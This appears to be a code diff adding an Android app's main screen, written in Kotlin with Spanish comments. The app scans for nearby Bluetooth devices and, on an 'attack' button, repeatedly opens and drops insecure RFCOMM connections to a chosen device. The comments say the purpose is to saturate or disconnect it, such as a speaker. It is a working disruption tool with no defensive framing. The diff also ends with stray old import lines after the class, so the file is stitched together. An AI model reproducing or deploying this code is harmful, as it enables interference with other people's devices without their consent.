@@ -1,5 +1,250 @@
 package com.ghp2.btinterferencelab
+import android.Manifest
+import android.bluetooth.BluetoothAdapter
+import android.bluetooth.BluetoothDevice
+import android.bluetooth.BluetoothSocket
+import android.content.BroadcastReceiver
+import android.content.Context
+import android.content.Intent
+import android.content.IntentFilter
+import android.content.pm.PackageManager
+import android.os.Bundle
+import android.os.Handler
+import android.os.Looper
+import android.util.Log
+import android.view.View
+import android.widget.*
+import androidx.appcompat.app.AppCompatActivity
+import androidx.core.app.ActivityCompat
+import java.io.IOException
+import java.util.UUID
+import kotlin.concurrent.thread
 
+class MainActivity : AppCompatActivity() {
+
+    private lateinit var btnScan: Button
+    private lateinit var tvStatus: TextView
+    private lateinit var listView: ListView
+    private lateinit var btnStartAttack: Button
+    private lateinit var btnStopAttack: Button
+
+    private val bluetoothAdapter: BluetoothAdapter? = BluetoothAdapter.getDefaultAdapter()
+    
+    // Lista de dispositivos encontrados (no vinculados necesariamente)
+    private val discoveredDevices = mutableListOf<BluetoothDevice>()
+    private lateinit var deviceAdapter: ArrayAdapter<String>
+
+    private var isAttacking = false
+    private var selectedDevice: BluetoothDevice? = null
+    
+    // UUID para Serial Port Profile (común en parlantes básicos)
+    private val uuidSPP = UUID.fromString("00001101-0000-1000-8000-00805F9B34FB")
+
+    override fun onCreate(savedInstanceState: Bundle?) {
+        super.onCreate(savedInstanceState)
+        setContentView(R.layout.activity_main)
+
+        // Inicializar vistas
+        btnScan = findViewById(R.id.btn_scan)
+        tvStatus = findViewById(R.id.tv_status)
+        listView = findViewById(R.id.device_list)
+        btnStartAttack = findViewById(R.id.btn_start_attack)
+        btnStopAttack = findViewById(R.id.btn_stop_attack)
+
+        // Configurar adaptador de lista
+        deviceAdapter = ArrayAdapter(this, android.R.layout.simple_list_item_1, emptyList())
+        listView.adapter = deviceAdapter
+        listView.choiceMode = ListView.CHOICE_MODE_SINGLE
+
+        // Listener para selección
+        listView.onItemClickListener = AdapterView.OnItemClickListener { _, view, position, _ ->
+            val device = discoveredDevices[position]
+            selectedDevice = device
+            tvStatus.text = "Seleccionado: ${device.name ?: device.address}"
+            btnStartAttack.isEnabled = true
+            
+            // Resaltar visualmente (opcional)
+            val textView = view as TextView
+            textView.setTextColor(resources.getColor(android.R.color.holo_blue_dark))
+        }
+
+        // Botón Escanear
+        btnScan.setOnClickListener {
+            if (!isScanning) {
+                startDiscovery()
+            } else {
+                stopDiscovery()
+            }
+        }
+
+        // Botón Atacar
+        btnStartAttack.setOnClickListener {
+            selectedDevice?.let { device ->
+                startInterference(device)
+            }
+        }
+
+        // Botón Detener
+        btnStopAttack.setOnClickListener {
+            stopInterference()
+        }
+
+        // Solicitar permisos si es necesario (Android 6+)
+        checkPermissions()
+    }
+
+    private var isScanning = false
+    private val discoveryReceiver = object : BroadcastReceiver() {
+        override fun onReceive(context: Context?, intent: Intent?) {
+            when (intent?.action) {
+                BluetoothDevice.ACTION_FOUND -> {
+                    val device = intent.getParcelableExtra<BluetoothDevice>(BluetoothDevice.EXTRA_DEVICE)
+                    if (device != null) {
+                        // Evitar duplicados
+                        if (!discoveredDevices.contains(device)) {
+                            discoveredDevices.add(device)
+                            // Actualizar UI en el hilo principal
+                            Handler(Looper.getMainLooper()).post {
+                                val names = discoveredDevices.map { it.name ?: it.address }
+                                deviceAdapter.addAll(names.sorted())
+                                deviceAdapter.notifyDataSetChanged()
+                            }
+                        }
+                    }
+                }
+                BluetoothAdapter.ACTION_DISCOVERY_FINISHED -> {
+                    isScanning = false
+                    btnScan.text = "Escanear Dispositivos"
+                    tvStatus.text = "Escaneo finalizado. Selecciona uno."
+                }
+            }
+        }
+    }
+
+    private fun startDiscovery() {
+        if (bluetoothAdapter == null) {
+            tvStatus.text = "Bluetooth no disponible"
+            return
+        }
+
+        if (!bluetoothAdapter.isEnabled) {
+            tvStatus.text = "Activa el Bluetooth"
+            return
+        }
+
+        // Limpiar lista anterior
+        discoveredDevices.clear()
+        deviceAdapter.clear()
+        
+        isScanning = true
+        btnScan.text = "Detener Escaneo"
+        tvStatus.text = "Buscando dispositivos..."
+
+        // Registrar receptor
+        registerReceiver(discoveryReceiver, IntentFilter(BluetoothDevice.ACTION_FOUND))
+        registerReceiver(discoveryReceiver, IntentFilter(BluetoothAdapter.ACTION_DISCOVERY_FINISHED))
+
+        // Iniciar escaneo
+        bluetoothAdapter.startDiscovery()
+    }
+
+    private fun stopDiscovery() {
+        try {
+            unregisterReceiver(discoveryReceiver)
+        } catch (e: Exception) {
+            // Ya estaba registrado o no existe
+        }
+        isScanning = false
+        btnScan.text = "Escanear Dispositivos"
+        tvStatus.text = "Escaneo detenido"
+    }
+
+    private fun startInterference(device: BluetoothDevice) {
+        if (isAttacking) return
+        
+        isAttacking = true
+        btnStartAttack.isEnabled = false
+        btnStopAttack.visibility = View.VISIBLE
+        btnStopAttack.isEnabled = true
+        tvStatus.text = "Atacando a: ${device.name ?: device.address}..."
+
+        thread {
+            while (isAttacking) {
+                var socket: BluetoothSocket? = null
+                try {
+                    // Usamos createInsecureRfcommSocketToServiceRecord para evitar requerir pairing
+                    socket = device.createInsecureRfcommSocketToServiceRecord(uuidSPP)
+                    
+                    // Conectar puede tardar unos segundos
+                    socket.connect()
+                    
+                    Log.d("Disruptor", "Conectado a ${device.name}")
+                    
+                    // Mantener conexión por un breve tiempo para saturar o desconectar
+                    Thread.sleep(200) 
+                    
+                    socket.close()
+                    Thread.sleep(100) // Pausa entre intentos
+                    
+                } catch (e: IOException) {
+                    Log.e("Disruptor", "Error de conexión: ${e.message}")
+                    try {
+                        socket?.close()
+                    } catch (ignored: IOException) {}
+                    
+                    // Si falla mucho, podrías añadir un delay mayor aquí
+                    Thread.sleep(500) 
+                } catch (e: InterruptedException) {
+                    break
+                }
+            }
+            
+            // Volver al hilo principal cuando termine
+            Handler(Looper.getMainLooper()).post {
+                updateUIStopped()
+            }
+        }
+    }
+
+    private fun stopInterference() {
+        isAttacking = false
+        updateUIStopped()
+    }
+
+    private fun updateUIStopped() {
+        btnStartAttack.isEnabled = true
+        btnStopAttack.visibility = View.GONE
+        btnStopAttack.isEnabled = false
+        tvStatus.text = "Ataque detendido"
+    }
+
+    private fun checkPermissions() {
+        // Permisos básicos para Bluetooth antiguo
+        if (ActivityCompat.checkSelfPermission(this, Manifest.permission.BLUETOOTH) != PackageManager.PERMISSION_GRANTED ||
+            ActivityCompat.checkSelfPermission(this, Manifest.permission.BLUETOOTH_ADMIN) != PackageManager.PERMISSION_GRANTED) {
+            ActivityCompat.requestPermissions(this, arrayOf(Manifest.permission.BLUETOOTH, Manifest.permission.BLUETOOTH_ADMIN), 1)
+        }
+        
+        // Para Android 12+ (API 31) necesitamos permisos específicos de descubrimiento y conexión
+        if (android.os.Build.VERSION.SDK_INT >= android.os.Build.VERSION_CODES.S) {
+            if (ActivityCompat.checkSelfPermission(this, Manifest.permission.BLUETOOTH_SCAN) != PackageManager.PERMISSION_GRANTED ||
+                ActivityCompat.checkSelfPermission(this, Manifest.permission.BLUETOOTH_CONNECT) != PackageManager.PERMISSION_GRANTED) {
+                ActivityCompat.requestPermissions(this, arrayOf(Manifest.permission.BLUETOOTH_SCAN, Manifest.permission.BLUETOOTH_CONNECT), 2)
+            }
+        }
+    }
+
+    override fun onDestroy() {
+        super.onDestroy()
+        // Asegurarse de detener el escaneo y el ataque al salir
+        stopInterference()
+        if (isScanning) {
+            try {
+                unregisterReceiver(discoveryReceiver)
+            } catch (e: Exception) {}
+        }
+    }
+}
 import android.Manifest
 import android.annotation.SuppressLint
 import android.app.Activity
